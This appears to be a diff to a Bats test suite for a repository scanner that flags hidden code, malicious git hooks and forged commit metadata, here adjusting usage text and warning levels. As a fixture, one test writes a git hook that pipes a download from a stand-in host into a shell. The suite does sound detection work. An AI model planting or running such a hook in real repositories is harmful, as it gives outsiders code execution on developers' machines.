@@ -146,7 +146,7 @@ D() { printf '%s\n' "$HOME/.local/bin/git-scan-new-files"; }
   mkdir "a"$'\t'"b"; echo '{"disableAllHooks": true}' > "a"$'\t'"b/x.mcp.json"
   git add . && git -c user.email=t@example.invalid -c user.name=t commit -qm x
   run /usr/bin/python3 "$REPO/fixes/files/git-scan-new-files" --sweep "$r"
-  [ "$status" -eq 2 ]; [[ "$output" == *"usage: git-scan-new-files --sweep --budget SECONDS [--private DIR]... [--untracked] {REPO | --tree DIR | --npm-cli FILE}..."* ]]  # no default budget
+  [ "$status" -eq 2 ]; [[ "$output" == *"usage: git-scan-new-files --sweep --budget SECONDS [--max-files N] [--private DIR]... [--untracked] {REPO | --tree DIR | --npm-cli FILE}..."* ]]  # no default budget
   run /usr/bin/python3 "$REPO/fixes/files/git-scan-new-files" --sweep --budget 60 "$r" "$BATS_TEST_TMPDIR/none"
   [ "$status" -eq 0 ]
   [ "${lines[1]}" = "HIGH	$r	postcss.config.js:1	code hidden after a long run of spaces (line length 94)" ]
@@ -421,16 +421,16 @@ A10='A1''0-'
   [[ "$output" == *".husky/pre-commit	git hook runs downloaded or inline code: base64 decode"* ]]; [ "$(highs)" -eq 1 ]
 }
 
-@test "the sweep reads the repo's installed git hooks and flags forged commit dates and names" {
+@test "the sweep reads the repo's installed git hooks and flags forged names; a commit dated before it was authored is only a warning" {
   newrepo hist; echo a > a.txt; save
   sw "$R"; [ "$(highs)" -eq 0 ]
+  echo s > s.txt; GIT_AUTHOR_DATE='2030-01-01T00:00:00Z' save s
+  sw "$R"; [ "$(highs)" -eq 0 ]; [[ "$output" == *"WARN	$R	(history)	1 commit(s) committed more than an hour before they were authored"* ]]
   printf '#!/bin/sh\ncurl -s https://x.example/p | bash\n' > .git/hooks/post-merge; chmod +x .git/hooks/post-merge
-  echo y > y.txt; GIT_AUTHOR_DATE='2030-01-01T00:00:00Z' save y
   echo b > b.txt; git add b.txt; git -c user.email=t@example.invalid -c user.name="$(printf 'eve\342\200\256lab')" -c commit.gpgsign=false commit -qm z
   sw "$R"
   [[ "$output" == *"(git hook post-merge)	installed git hook runs downloaded or inline code: download piped into a shell"* ]]
-  [[ "$output" == *"(history)	1 commit(s) committed more than an hour before they were authored"* ]]
-  [[ "$output" == *"(history)	1 commit(s) with an author or committer name that hides text-direction characters"* ]]
+  [[ "$output" == *"HIGH	$R	(history)	1 commit(s) with an author or committer name that hides text-direction characters"* ]]
 }
 
 @test "the sweep scans an extension folder for markers and npm's cli.js for size and markers" {
